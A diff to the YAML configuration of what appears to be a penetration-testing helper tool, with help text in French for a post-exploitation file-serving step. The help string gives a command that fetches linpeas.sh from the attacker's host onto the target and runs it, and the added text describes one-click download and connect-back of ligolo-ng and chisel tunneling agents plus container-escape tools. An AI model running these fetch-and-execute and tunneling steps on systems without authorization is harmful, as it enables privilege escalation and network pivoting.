@@ -2311,7 +2311,7 @@ tools:
     phase: post
     needs: python3
     cmd: python3 -m http.server {http_port} -d {peas_dir}
-    help: "Sur la cible : curl -fo /tmp/linpeas.sh http://LHOST:PORT/linpeas.sh && chmod +x /tmp/linpeas.sh, puis lance /tmp/linpeas.sh à la main. Range aussi deepce.sh et cdk (évasion de conteneur) dans ce dossier : boutons « Conteneur ? », « deepce » et « CDK » du shell."
+    help: "Sur la cible : curl -fo /tmp/linpeas.sh http://LHOST:PORT/linpeas.sh && chmod +x /tmp/linpeas.sh, puis lance /tmp/linpeas.sh à la main. Range aussi deepce.sh et cdk (évasion de conteneur) dans ce dossier : boutons « Conteneur ? », « deepce » et « CDK » du shell. Range-y aussi les binaires agent (ligolo-ng) et chisel : boutons « ligolo agent » et « chisel client » du shell, qui téléchargent et se connectent en un clic sans rien installer à la main sur la cible."
 
   - id: chocoprivesc
     name: Analyser avec ChocoPrivesc
